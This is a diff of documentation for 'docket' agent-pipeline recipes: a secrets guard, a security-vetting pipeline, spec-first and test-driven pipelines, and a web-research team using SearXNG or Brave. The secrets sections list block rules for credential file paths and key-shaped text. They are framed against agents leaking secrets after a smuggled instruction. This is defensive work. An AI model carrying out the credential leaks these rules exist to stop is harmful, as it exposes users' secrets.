-A policy pack: two guardrail policies, no roles, no pipeline, no members.
+### What it is for
 
-**Threat model, in three sentences.** An agent debugging a failing build, or one following an
-instruction smuggled into its context, can read a real credential and either write it somewhere
-it should never live (committing a `.env` or an SSH private key) or carry it in a tool call's own
-text. Path-shaped predicates catch the first case regardless of the file's contents (an empty `.env`
-is just as sensitive a target as a populated one), and text-shaped predicates catch the second
-regardless of which file or tool carried the secret, because a credential can leak through a `bash`
-command's own arguments just as easily as through `write`/`edit`. This pack narrows both.
-Redacting a credential out of a hop's output is built in and always on
-(`docket.governance.secrets.redact`), so the pack carries no output rule.
+Keep credentials out of files and tool calls. An agent debugging a failing build, or one following
+an instruction smuggled into its context, can read a real credential and then write it where it
+should never live (a `.env` file or a private key in the repository) or carry it in the text of a
+tool call. This policy pack blocks both: path-shaped rules catch the first whatever the file holds
+(an empty `.env` is as sensitive a target as a full one), and text-shaped rules catch the second
+whichever tool carries it, `bash` included.
 
-### Apply it
+### What it adds
 
-```bash
-docket init --recipe secrets-guard          # a new pod for the current directory
-docket pod update secrets-guard    # onto an existing pod
-```
+Two guardrail policies, for every role, and nothing else: no member, role or pipeline. Each one
+blocks.
 
-`apply` validates both policy files and plans them (`policy` items only), and is safe to
-run again (a second run plans every item `skip`). `--dry-run` prints the plan without writing.
+- `policies/secrets-guard-block-paths.yaml`: a `write` or `edit` to `**/.env*`, `**/*.pem`,
+  `**/*.key`, `**/id_rsa*` or `**/*.p12`.
+- `policies/secrets-guard-block-credential-text.yaml`: any tool call whose rendered text carries a
+  private-key header, an AWS access-key id, or an `sk`-prefixed bearer token.
 
-### See it fire
+### How to use it
 
 ```bash
-docket pod update secrets-guard
-docket pod check "" --role implementer --tool write --arg path=config/.env
-docket pod check "" --role implementer --tool write --arg path=README.md
+docket init --recipe secrets-guard    # a new pod for the current repository
+docket pod update secrets-guard       # onto an existing pod
 ```
 
-The first names `secrets-guard-block-paths` and blocks; the second (an ordinary path) allows.
+`docket pod update` checks both policy files before it writes anything and is safe to run again;
+`--dry-run` shows the plan without writing.
 
-### Files
+See it fire:
 
-- `pod.yaml` -- `kind: pod`, `name: secrets-guard`, `description`; no `members`.
-- `policies/secrets-guard-block-paths.yaml` -- an `anyOf` of `{tool: write|edit, path: ...}`
-  pairs over `**/.env*`, `**/*.pem`, `**/*.key`, `**/id_rsa*`, `**/*.p12`; blocks.
-- `policies/secrets-guard-block-credential-text.yaml` -- a `matches` over the rendered call for
-  a private-key header, an AWS access-key id shape, or an `sk`-prefixed bearer-token shape, no
-  tool restriction; blocks.
+```bash
+docket pod check "" --role implementer --tool write --arg path=config/.env    # blocks
+docket pod check "" --role implementer --tool write --arg path=README.md      # allows
+```
 
-### Undo
+To undo:
 
 ```bash
 rm ~/.docket/config/pods/<project>/policies/secrets-guard-block-paths.yaml
 rm ~/.docket/config/pods/<project>/policies/secrets-guard-block-credential-text.yaml
 ```
+
+### What it does not do
+
+- It carries no output rule: docket already redacts credentials from a hop's output, with or
+  without this pack.
+- It matches shapes, not secrets: a credential in another format passes, and a test fixture that
+  looks like a key is blocked.
+- It covers the tool calls docket dispatches for agents, not the whole machine.
 
 ## secure-build
 
@@ -1100,51 +1158,52 @@ docket init --recipe secure-build
 docket pod update secure-build
 ```
 
-Add a read-only Security Vetter to a codebase pod: the Implementer's change must get an
-explicit `APPROVE` from the vetter before the task counts as done, with one bounded rework
-cycle back to the Implementer on `REQUEST-CHANGES`.
+### What it is for
 
-### Apply it
+A security review before a change counts as done. A read-only Security Vetter must answer
+`APPROVE` on the Implementer's change, and a write of secret-shaped content waits for a person
+whatever the vetter decides.
 
-For a new pod, or onto one that already has its `lead` and `implementer`:
+### What it adds
+
+- `roles/security-vetter.yaml` and `roles/security-vetter.md`: a custom role on the strong model
+  class that cannot `write`, `edit` or run `bash`, and answers `APPROVE` or `REQUEST-CHANGES`.
+- `pipeline.yaml`, bound as the pod's pipeline: `plan` (Lead) -> `build` (Implementer, gated on its
+  verify command, 900-second timeout) -> `vet` (Security Vetter). `REQUEST-CHANGES` sends the task
+  back to `build` once.
+- `skills/security-review/SKILL.md`: a review checklist (injection points, secrets in the diff,
+  unsafe deserialization, path traversal, dependency changes, authentication and authorization)
+  that the vetter reads on demand with the `skill` tool.
+- `policies/require-approval-secret-writes.yaml`: for the Implementer, a `write` or `edit` to a
+  `.env*` path, or a call carrying a private-key header, asks a person before it runs.
+- One member, `security-vetter`.
+
+### How to use it
 
 ```bash
-docket init --recipe secure-build          # a new pod for the current repository
-docket pod update secure-build    # onto an existing pod
+docket init --recipe secure-build    # a new pod for the current repository
+docket pod update secure-build       # onto an existing pod
 ```
 
-`pod.yaml` names the one member this recipe adds (`security-vetter`); `apply` validates the
-role, the policy pack, the resulting roster, and `pipeline.yaml` before writing anything, and is
-safe to run again (a second run plans every item `skip`). `--dry-run` prints the plan without
-writing. The bundled `policies/require-approval-secret-writes.yaml` is applied along with
-everything else, so a secret-shaped write always asks a human, independent of the vetter's own
-verdict.
+`docket pod update` checks the role, the policy, the roster and the pipeline before it writes
+anything and is safe to run again; `--dry-run` shows the plan without writing. The role, the skill
+and the policy are written into the pod's own configuration, `~/.docket/config/pods/<project>/`.
 
-### Files
-
-- `pod.yaml` — what `apply` reads: `kind: pod`, `name: secure-build`, `members:
-  [security-vetter]`.
-- `roles/security-vetter.yaml` (+ `roles/security-vetter.md`) — the custom role, short form:
-  `cannot: [write, edit, bash]`, `verdict: [APPROVE, REQUEST-CHANGES]`.
-- `pipeline.yaml` — `lead -> implementer (mechanical gate, its own verifyCmd) ->
-  security-vetter (verdict gate, rework -> implementer, maxCycles 1)`.
-- `skills/security-review/SKILL.md` — an Agent Skill, applied whole into the pod's own
-  `config/pods/<project>/skills/security-review/`; a concrete review checklist (injection points, secrets in
-  the diff, unsafe deserialization, path traversal, dependency changes, auth checks) the
-  vetter reads on demand by calling the `skill` tool with `name: security-review`.
-- `policies/require-approval-secret-writes.yaml` — applied into the pod's own policy directory;
-  for the Implementer, an `anyOf` of `{tool: write, path: '**/.env*'}`, `{tool: edit, path:
-  '**/.env*'}` and a private-key-header `matches`, which asks on the call itself, so a
-  secret-shaped write waits for a person regardless of the vetter's own review.
-
-### Undo
+To undo:
 
 ```bash
 docket pod unset pipeline
 docket pod remove <project>-security-vetter
 rm ~/.docket/config/pods/<project>/policies/require-approval-secret-writes.yaml
 rm -r ~/.docket/config/pods/<project>/skills/security-review
+rm ~/.docket/config/pods/<project>/roles/security-vetter.yaml ~/.docket/config/pods/<project>/roles/security-vetter.md
 ```
+
+### What it does not do
+
+- The vetter reads the change; it runs no scanner and no tests.
+- The policy covers `.env*` paths and private-key headers only; for wider credential checks, add
+  the `secrets-guard` recipe.
 
 ## spec-first
 
@@ -1157,46 +1216,47 @@ docket init --recipe spec-first
 docket pod update spec-first
 ```
 
-**Practice:** specification-first (spec-driven) development.
+### What it is for
 
-**Source idea:** write the specification and get it approved before any implementation exists,
-so a design mistake is caught on paper rather than in a diff.
+Specification-first development: the specification is written and approved before any
+implementation exists, so a design mistake is caught on paper rather than in a diff.
 
-**What docket's gates make structural:** `approve-spec` is a real verdict gate — a Reviewer's
-`REQUEST-CHANGES` sends the task back to `spec` (bounded to one rework cycle), and `build` cannot run
-until that gate passes `APPROVE`. The same Reviewer's `APPROVE`/`REQUEST-CHANGES` gate after
-`build` is a separate, independent gate: an approved spec does not itself excuse a bad diff.
+### What it adds
 
-### Apply it
+- `pipeline.yaml`, bound as the pod's pipeline:
+  - `spec`: the Writer drafts the specification in a file, and no implementation code.
+  - `approve-spec`: the Reviewer's verdict. `REQUEST-CHANGES` sends the task back to `spec` once;
+    `build` does not run until this step answers `APPROVE`.
+  - `build`: the Implementer, gated on its verify command.
+  - `review`: the Reviewer again, on the diff. `REQUEST-CHANGES` sends the task back to `build`
+    once. An approved spec does not excuse a bad diff.
+- `skills/writing-a-spec/SKILL.md`: the shape of a spec a Reviewer can approve and an Implementer
+  can build from. It is listed in the agents' prompt and read on demand with the `skill` tool.
+- Two members, `writer` and `reviewer`, each added if the pod has none.
 
-For a new pod, or onto one that already has its `lead` and `implementer`:
+### How to use it
 
 ```bash
-docket init --recipe spec-first          # a new pod for the current repository
-docket pod update spec-first    # onto an existing pod
+docket init --recipe spec-first    # a new pod for the current repository
+docket pod update spec-first       # onto an existing pod
 ```
 
-`pod.yaml` names the two members this recipe adds (`writer`, `reviewer`); `apply`
-validates the roster and `pipeline.yaml` before writing anything, and is safe to run again (a
-second run plans every item `skip`). `--dry-run` prints the plan without writing.
+`docket pod update` checks the roster, the skill and the pipeline before it writes anything and is
+safe to run again; `--dry-run` shows the plan without writing.
 
-### Files
-
-- `pod.yaml` — what `apply` reads: `kind: pod`, `name: spec-first`, `members: [writer,
-  reviewer]`.
-- `pipeline.yaml` — `spec` (Writer drafts the specification) -> `approve-spec` (Reviewer,
-  APPROVE/REQUEST-CHANGES verdict, rework -> spec, maxCycles 1) -> `build` (Implementer, gated on its own
-  verify command) -> `review` (Reviewer, APPROVE/REQUEST-CHANGES verdict, rework -> build,
-  maxCycles 1).
-- `skills/writing-a-spec/SKILL.md` -- the shape of a spec a Reviewer can approve and an Implementer can build from; listed in the prompt, read on demand with the `skill` tool.
-
-### Undo
+To undo (remove a member only if this recipe added it):
 
 ```bash
 docket pod unset pipeline
 docket pod remove <project>-writer
 docket pod remove <project>-reviewer
+rm -r ~/.docket/config/pods/<project>/skills/writing-a-spec
 ```
+
+### What it does not do
+
+- It does not check that the code matches the spec; the Reviewer judges that on `review`.
+- It does not fix where the spec file lives; the Writer chooses a new or existing file.
 
 ## spec-writer
 
@@ -1209,43 +1269,54 @@ docket init --recipe spec-writer
 docket pod update spec-writer
 ```
 
-**Practice:** test-driven implementation where a different model writes the tests.
+### What it is for
 
-**Source idea:** write the tests first, from the brief alone, with one model; then implement
-against them with another. A model that writes both the tests and the code can make them agree
-with each other instead of with the brief.
+Tests first, written by a different model. One model writes tests from the brief alone; another
+implements against them. A model that writes both the tests and the code can make them agree with
+each other instead of with the brief.
 
-**What docket's gates make structural:** the write-tests step runs before the Implementer and
-is briefed separately to write failing tests from the brief alone. The implementation step is
-gated on `verify: true` (the Implementer's own verify command), so tests must pass to proceed.
-The two steps pin different models (`openai/gpt-4.1-mini` writes the tests,
-`anthropic/claude-sonnet-4-6` implements), whatever the pod's default or any `docket setup model set`
-pin. Set `ANTHROPIC_API_KEY` and `OPENAI_API_KEY` (environment or `secrets.json`) first. To check
-that the new tests really fail on the base, add the `anti-tautology` recipe's step.
+### What it adds
 
-### Apply it
+- `pipeline.yaml`, bound as the pod's pipeline:
+  - `write-tests`: the Implementer role on `openai/gpt-4.1-mini`, told to write failing tests from
+    the brief and no implementation code.
+  - `build`: the Implementer on `anthropic/claude-sonnet-4-6`, gated on its verify command, so the
+    tests must pass for the task to finish.
+- The `model:` on each step wins over the pod's default and over any `docket setup model set` pin.
+- No member, role or setting.
 
-For a new pod, or onto one that already has its `lead` and `implementer`:
+### How to use it
+
+Both providers must be reachable before a task runs. `--no-preset` registers a provider without
+changing the model of every role:
 
 ```bash
-docket init --recipe spec-writer          # a new pod for the current repository
-docket pod update spec-writer    # onto an existing pod
+docket setup provider add anthropic --no-preset
+docket setup provider add openai --no-preset
 ```
 
-`pod.yaml` carries a `description` only (the recipe adds no new members or settings);
-`apply` validates the pipeline before writing anything, and is safe to run again (a second
-run plans every item `skip`). `--dry-run` prints the plan without writing.
+`ANTHROPIC_API_KEY` and `OPENAI_API_KEY` in the environment also work.
 
-### Files
+```bash
+docket init --recipe spec-writer    # a new pod for the current repository
+docket pod update spec-writer       # onto an existing pod
+```
 
-- `pod.yaml` — what `apply` reads: `kind: pod`, `name: spec-writer`, `description`.
-- `pipeline.yaml` — `write-tests` (Implementer role, `model: openai/gpt-4.1-mini`, test-writing instructions) -> `build` (Implementer, `model: anthropic/claude-sonnet-4-6`, gated on its own verify command).
+`docket pod update` checks the pipeline before it writes anything and is safe to run again;
+`--dry-run` shows the plan without writing.
 
-### Undo
+To undo:
 
 ```bash
 docket pod unset pipeline
 ```
+
+### What it does not do
+
+- It does not check that the new tests fail before `build`; that is an instruction to the model.
+  To enforce it, copy the `check-tests-fail-on-base` step of the `anti-tautology` recipe into this
+  pipeline after `build`.
+- It has no planning step and no review.
 
 ## strong-plan-cheap-edit
 
@@ -1258,38 +1329,45 @@ docket init --recipe strong-plan-cheap-edit
 docket pod update strong-plan-cheap-edit
 ```
 
-Lead -> Implementer. The Lead plans on the strong model class (`model: strong` on its step)
-and the Implementer edits on the cheap model class (`model: cheap` on its step). The edit is
-gated on the pod's verify command (`verify: true`). A failed gate sends the task back to the
-Implementer once (`on: {fail: {goto: build, max: 1}}`).
+### What it is for
 
-The pod's `verifyCmd` setting supplies the command the gate runs; this recipe does not set it.
+Spend the strong model class where judgement matters. The Lead plans on the strong class and the
+Implementer carries the plan out on the cheap class, with the verify command as the check.
 
-### Apply it
+### What it adds
 
-For a new pod, or onto one that already has its `lead`:
+- `pipeline.yaml`, bound as the pod's pipeline: `plan` (Lead, `model: strong`) -> `build`
+  (Implementer, `model: cheap`, gated on the pod's verify command). A failed gate sends the task
+  back to `build` once.
+- One member, `implementer`, added if the pod has none.
+- `shape: build`: it applies to a pod on the `build` blueprint only.
+
+### How to use it
 
 ```bash
-docket init --recipe strong-plan-cheap-edit    # a new pod for the current directory
+docket init --recipe strong-plan-cheap-edit    # a new pod for the current repository
 docket pod update strong-plan-cheap-edit       # onto an existing pod
 ```
 
-`pod.yaml` names the one member this recipe adds: `implementer`. `apply` validates the roster
-and `pipeline.yaml` before writing anything, and is safe to run again (a second run plans every
-item `skip`). `--dry-run` prints the plan without writing.
+The gate runs the pod's verify command; set it if the pod has none:
 
-### Files
+```bash
+docket pod set verify "<test command>" --member <project>-implementer
+```
 
-- `pod.yaml` - what `apply` reads: `members: [implementer]`.
-- `pipeline.yaml` - `plan` (Lead, `model: strong`) -> `build` (Implementer, `model: cheap`,
-  gated on its verify command, fail -> build, maxCycles 1).
+`docket pod update` checks the roster and the pipeline before it writes anything and is safe to
+run again; `--dry-run` shows the plan without writing.
 
-### Undo
+To undo:
 
 ```bash
 docket pod unset pipeline
-docket pod remove <project>-implementer
 ```
+
+### What it does not do
+
+- It does not set the verify command.
+- It has no review: the verify command is the only gate.
 
 ## tdd
 
@@ -1302,44 +1380,49 @@ docket init --recipe tdd
 docket pod update tdd
 ```
 
-**Practice:** test-driven development (red -> green -> refactor).
+### What it is for
 
-**Source idea:** write a failing test first, then the smallest change that makes it pass (Kent
-Beck's red-green-refactor cycle).
+Test-driven development (Kent Beck's red, green, refactor): write a failing test first, then the
+smallest change that makes it pass. The recipe checks the "red" step by running the tests, so an
+Implementer cannot skip it.
 
-**What docket's gates make structural:** `check-red` is not advice — it is a `run` command step
-that actually executes the test suite and fails the whole task if the new test does not fail, so
-an Implementer cannot skip "red" and go straight to "green". `green`'s own verify command is a
-second, independent mechanical gate; nothing here counts as done on an agent's own say-so.
+### What it adds
 
-### Apply it
+- `pipeline.yaml`, bound as the pod's pipeline:
+  - `red`: the Implementer writes exactly one new failing test and changes nothing else.
+  - `check-red`: a command step that runs `python3 -m pytest -q`. If the tests pass, the task
+    fails; if they fail, as they should, the task goes on to `green`.
+  - `green`: the Implementer makes the test pass, gated on its verify command.
+- `skills/test-first/SKILL.md`: how to write the one failing test and make it pass without
+  widening scope. It is listed in the agents' prompt and read on demand with the `skill` tool.
+- No member: the pipeline uses the pod's `implementer`.
 
-For a new pod, or onto one that already has its `lead` and `implementer`:
+### How to use it
 
 ```bash
-docket init --recipe tdd          # a new pod for the current repository
-docket pod update tdd    # onto an existing pod
+docket init --recipe tdd    # a new pod for the current repository
+docket pod update tdd       # onto an existing pod
 ```
 
-`pod.yaml` adds no member (the pipeline needs only the pod's `lead` and `implementer`); `apply`
-validates the roster and `pipeline.yaml` before writing anything, and is safe to run again (a second run plans every item
-`skip`). `--dry-run` prints the plan without writing.
+`docket pod update` checks the roster, the skill and the pipeline before it writes anything and is
+safe to run again; `--dry-run` shows the plan without writing.
 
-### Files
+`check-red` runs `python3 -m pytest -q` as written: a command step's `run` takes no `${name}`
+variables. For another test runner, run `docket pod export <dir>`, change that line in
+`<dir>/pipeline.yaml`, then run `docket pod update <dir>`.
 
-- `pod.yaml` — what `apply` reads: `kind: pod`, `name: tdd`, no members.
-- `pipeline.yaml` — `red` (Implementer writes exactly one failing test) -> `check-red` (a `run`
-  command step, routed `on: {pass: fail, fail: green}` so the task fails outright if the new test
-  does not actually fail) -> `green` (Implementer, gated on its own verify command). `check-red`'s command is the literal `python3 -m pytest -q` — the
-  pipeline format's `run` field carries no `${var}`-style interpolation (only a step's
-  `instructions` does), so edit this line by hand if the project's test runner is something else.
-- `skills/test-first/SKILL.md` -- how to write the one failing test and make it pass without widening scope; listed in the prompt, read on demand with the `skill` tool.
-
-### Undo
+To undo:
 
 ```bash
 docket pod unset pipeline
+rm -r ~/.docket/config/pods/<project>/skills/test-first
 ```
+
+### What it does not do
+
+- `check-red` runs the whole suite, not only the new test: any failing test lets the task go on to
+  `green`.
+- It has no refactor step and no review.
 
 ## web-research
 
@@ -1352,22 +1435,71 @@ docket init --recipe web-research
 docket pod update web-research
 ```
 
-Lead -> (Researcher A | Researcher B | Researcher C, in parallel) -> Analyst -> Writer.
+### What it is for
 
-The Lead splits the question into sub-questions. Three Researchers run on the cheap model
-class (`model: cheap` on each child step) with disjoint instructions: two work the web, the
-third works the repository with `grep` and `read`. docket has no search tool of its own: the
-pod declares a search service (`kind: service`, named `search`) and each web Researcher calls
-its `svc__search__search` operation, then reads the pages it picks with `fetch`. A PDF among
-them is read by docket's own interpreter inside the jail. The pages stay in the Researcher's own
-session; only its reply reaches the Analyst as a handoff. The Analyst and the Writer are the
-starter `analyst` and `writer` roles.
+Answer a question from the web and the repository at once. The Lead splits the question into
+sub-questions; three Researchers on the cheap model class work them in parallel, two on the web and
+one in the repository; the Analyst draws conclusions from their replies and the Writer drafts the
+answer.
 
-### Search
+### What it adds
 
-A search site is not a search tool: measured on 2026-11-04, DuckDuckGo answered a challenge page to
-20 of 20 queries and Bing returned links unrelated to the query. A pod searches through a service
-it declares, and there are two ways to have one:
+- `pipeline.yaml`, bound as the pod's pipeline: `lead` (Lead) -> `research` (a parallel group of
+  `web-a`, `web-b` and `repo`, all Researchers on `model: cheap`) -> `analyst` -> `writer`.
+  - Each web Researcher searches with the pod's `svc__search__search` operation, then reads the
+    pages it picks with `fetch`. A PDF among them is read by docket's own interpreter inside the
+    jail.
+  - The repository Researcher uses `grep` and `read` only.
+  - The pages stay in each Researcher's own session; only its reply reaches the Analyst.
+- `services/search.yaml`: the service `search`, one `GET /search` operation (`q`, `format=json`),
+  access `read`, on a local SearXNG at `http://127.0.0.1:8888`. Applied into the pod.
+- `searxng/settings.yml`: the settings the SearXNG container reads. Not applied:
+  `docket setup search searxng` copies it under the home with a random `secret_key`.
+- `brave/services/search.yaml`: the same service for the Brave Search API (`q`, `count`; access
+  `read`). Not applied: `docket setup search brave` copies it into the pod.
+- Three members, `researcher`, `analyst` and `writer`, each added if the pod has none.
+- `needs: [fetch-hosts, search-host, isolation]` in `pod.yaml`: `docket init --recipe` and
+  `docket pod update` print which of these are still missing, each with the command that fixes it.
+
+### How to use it
+
+```bash
+docket init --recipe web-research    # a new pod for the current repository
+docket pod update web-research       # onto an existing pod
+```
+
+`docket pod update` checks the roster, `services/search.yaml` and the pipeline before it writes
+anything and is safe to run again; `--dry-run` shows the plan without writing.
+
+The recipe needs three things the operator sets up. A team that works in a folder (the `respond`
+blueprint) needs only the third: under the jail its `fetch` reads any public host with no list. A
+team on a repository needs all three.
+
+1. The hosts whose pages the Researchers may read, for a team on a repository or one whose jail
+   does not run. `fetchDomains` replaces the pod's list, so give the whole list:
+
+   ```bash
+   docket pod set fetchDomains '*.wikipedia.org,docs.python.org'
+   ```
+
+   `*.wikipedia.org` covers every subdomain but not the apex. The search service is reached by
+   docket's own process, not by `fetch`, so its host is not listed here.
+
+2. A search service that answers (see "Search" below). `search-host` is met when the service
+   named `search` is declared and a `GET` of its base URL answers within two seconds. It never
+   blocks an update, and pages the agent already knows still read without it.
+
+3. Isolation on, because docket reads PDFs in the jail:
+
+   ```bash
+   docket setup sandbox on
+   ```
+
+#### Search
+
+docket has no search tool of its own, and a search site is not a search API: tried directly,
+DuckDuckGo answered with a challenge page and Bing with links unrelated to the query. A pod
+searches through a service it declares, named `search`. There are two ways to have one:
 
 | | SearXNG (the default) | Brave Search API |
 | --- | --- | --- |
@@ -1375,9 +1507,8 @@ it declares, and there are two ways to have one:
 | Runs | in Docker on this machine, `127.0.0.1:8888` | at the provider |
 | Set up | `docket setup search searxng` | `docket setup search brave` (the key from a hidden prompt or `--stdin`) |
 
-The recipe ships the SearXNG service, so `docket init --recipe web-research` and `docket pod update
-web-research` already declare it in the pod (`services/search.yaml`). One command writes the
-settings the container needs and prints the one line that starts it:
+The recipe already declares the SearXNG service in the pod. One command writes the settings the
+container needs and prints the line that starts it:
 
 ```bash
 docket setup search searxng            # for the pod of the current directory; --pod NAME for another
@@ -1388,13 +1519,10 @@ docket pod show                        # needs search-host: ready once the conta
 The command is safe to run again: it keeps the settings (and the key in them), leaves a matching
 service document as it is and prints the line again. docket never starts or supervises the
 container. The settings turn JSON output on and SearXNG's limiter off, because the instance
-listens on the loopback only. One service named `search` per pod: a different provider replaces
-`services/search.yaml`, so the pipeline does not change.
+listens on the loopback only. There is one service named `search` per pod: another provider
+replaces `services/search.yaml`, and the pipeline does not change.
 
-Limits: SearXNG forwards the query to public engines, which can throttle heavy use; a burst of
-queries or a week of use has not been measured.
-
-#### Brave Search API (optional)
+For Brave:
 
 ```bash
 printf '%s' "$BRAVE_KEY" | docket setup search brave --stdin   # for the pod of the current directory; --pod NAME for another
@@ -1402,98 +1530,17 @@ docket pod show                        # needs search-host: ready (brave)
 ```
 
 The command reads the key from a hidden prompt on a terminal or from `--stdin`, never from an
-argument, stores it as the secret `brave-search` and writes `brave/services/search.yaml` as the
-pod's `services/search.yaml`, replacing the SearXNG document: one service named `search` per
-pod, so the pipeline does not change. The header `X-Subscription-Token` carries
+argument, stores it as the secret `brave-search`, and writes `brave/services/search.yaml` as the
+pod's `services/search.yaml`, replacing the SearXNG one. The header `X-Subscription-Token` carries
 `${secret:brave-search}`; the document holds the reference, never the key. The key never travels
-over docket's HTTP API: a plan of record (Tack) sees the provider in the pod report (`search`) and
-switches it by applying a directory whose `services/search.yaml` is the one it wants, and for
-Brave the report's `fix` is the command to run on the machine (`docket setup secret set
-brave-search --stdin`). `search-host` counts Brave as ready when that secret is stored; docket
-makes no call to Brave to find out, because a probe would spend the key's quota. Switch back with
+over docket's HTTP API: a plan of record sees the provider in the pod report (`search`) and
+switches it by applying a directory whose `services/search.yaml` is the one it wants; for Brave
+the report's `fix` is the command to run on the machine (`docket setup secret set brave-search
+--stdin`). `search-host` counts Brave as ready when that secret is stored; docket makes no call to
+Brave to find out, because a probe would spend the key's quota. Switch back with
 `docket setup search searxng`, which keeps the stored key.
 
-**Brave's terms: what was verified and what was not (read 2026-11-05).** The pages were read with
-a fetch tool that summarises them, so the quotes below are the tool's, each under 125
-characters, not a copy of the page.
-
-- Verified: the API terms (api-dashboard.search.brave.com/terms-of-service) are headed "Last
-  updated: 1 Sep, 2026". Section 3(b)(i) lists, among what the customer may not do: "store, cache,
-  or create a database of Search Results, in whole or in part, other than transient storage".
-  Section 3(b)(xiii) lists using the Search Results "to create, evaluate, train, re-train,
-  fine-tune, benchmark or otherwise improve" AI models or services. Section 13(c)(ii) requires
-  destroying Search Results on termination "(except as otherwise provided in an Order Form)".
-- Verified: brave.com/search/api answers whether results may be stored with "Yes, with a plan that
-  includes storage rights.", and links no API-specific terms of its own.
-- Not verified: which plans include storage rights (the pricing documentation page rendered
-  without its plan details), and the exact wording of the transient-storage allowance, which the
-  tool paraphrased. The page's prices and free credit read differently in different sections, so
-  none is repeated here: read brave.com/search/api before you subscribe.
-- Not decided by anyone: whether docket's use fits "transient storage". docket keeps a tool
-  result after the turn that made it: it stays in the Researcher's session, so it is in the
-  context of the next turns, and it is written to the task's trace until trace retention removes
-  it (an exporter you enabled at a privacy level that carries tool output would receive it too).
-  Under the terms as read, that is storage beyond a single turn unless your plan has storage
-  rights or an Order Form says otherwise. docket does not train or evaluate a model on results.
-  Read the terms and your plan before running a production research team on Brave. SearXNG
-  involves no Brave term; the public engines it queries have their own.
-
-### Prerequisites
-
-Three things must be in place before the web Researchers can work. A team that works in a folder
-(the `respond` blueprint) needs only the third, isolation: under the jail it reads any public host with
-no list. A team on a repository needs hosts as well. All are set by the operator,
-not by this recipe, and `pod.yaml` declares them as `needs:` so `docket init --recipe` and
-`docket pod update` print which are still missing, each with the one command that fixes it.
-
-1. The hosts whose pages the Researchers may read (ADR 0036 decision 17), for a team on a
-   repository or one whose jail does not run. `fetchDomains` replaces the pod's list, so give the whole list:
-
-   ```bash
-   docket pod set fetchDomains '*.wikipedia.org,docs.python.org'
-   ```
-
-   `*.wikipedia.org` covers every subdomain but not the apex. The search service is reached by
-   docket's own process, not by `fetch`, so its host is not listed here.
-
-2. A search service that answers (the section above). `search-host` is met only when the service
-   named `search` is declared and a `GET` of its base URL gets an answer within two seconds; it
-   never blocks an apply, and the pages the agent already knows still read without it.
-
-3. Isolation on, which PDFs need because docket reads them in the jail:
-
-   ```bash
-   docket setup sandbox on
-   ```
-
-### Apply it
-
-For a new pod, or onto one that already has its `lead`:
-
-```bash
-docket init --recipe web-research    # a new pod for the current directory
-docket pod update web-research       # onto an existing pod
-```
-
-`pod.yaml` names the three members this recipe adds: `researcher`, `analyst` and `writer`.
-`apply` validates the roster, `services/search.yaml` and `pipeline.yaml` before writing anything,
-and is safe to run again (a second run plans every item `skip`). `--dry-run` prints the plan
-without writing.
-
-### Files
-
-- `pod.yaml` - what `apply` reads: `members: [researcher, analyst, writer]` and
-  `needs: [fetch-hosts, search-host, isolation]`.
-- `pipeline.yaml` - `lead` (Lead) -> `research` (parallel group: `web-a`, `web-b` and `repo`,
-  all Researchers on `model: cheap`) -> `analyst` -> `writer`.
-- `services/search.yaml` - the service `search`: one `GET /search` operation (`q`, `format=json`),
-  access `read`, on `http://127.0.0.1:8888`. Applied into the pod.
-- `searxng/settings.yml` - the settings the SearXNG container reads. Not applied: `docket setup
-  search searxng` copies it under the home with a random `secret_key`.
-- `brave/services/search.yaml` - the same service for the Brave Search API (`q`, `count`; access
-  `read`). Not applied: `docket setup search brave` copies it into the pod.
-
-### Undo
+To undo (remove a member only if this recipe added it):
 
 ```bash
 docket pod unset pipeline
@@ -1503,3 +1550,23 @@ docket pod remove <project>-writer
 docker rm -f docket-searxng           # the container, if you started it
 docket setup secret remove brave-search   # the Brave key, if you stored one
 ```
+
+### What it does not do
+
+- It does not start or supervise SearXNG. SearXNG forwards each query to public engines, which can
+  throttle heavy use; a burst of queries or a week of use has not been measured.
+- It does not decide whether Brave's terms allow your use. As read on 2026-11-05 (the API terms
+  are headed "Last updated: 1 Sep, 2026"):
+  - Section 3(b)(i) forbids storing, caching or building a database of Search Results "other than
+    transient storage"; section 3(b)(xiii) forbids using them to create, train, evaluate or
+    benchmark AI models or services; section 13(c)(ii) requires destroying them on termination
+    unless an Order Form says otherwise.
+  - brave.com/search/api says results may be stored "with a plan that includes storage rights". Which
+    plans include them, and the exact wording of the transient-storage allowance, were not
+    confirmed; read brave.com/search/api and the terms before you subscribe.
+  - docket keeps a tool result after the turn that made it: it stays in the Researcher's session
+    for the next turns, and in the task's trace until trace retention removes it (and in an
+    exporter you enabled at a privacy level that carries tool output). Under the terms as read,
+    that is storage beyond a single turn unless your plan or an Order Form allows it. docket does
+    not train or evaluate a model on results. SearXNG involves no Brave term; the public engines
+    it queries have their own.
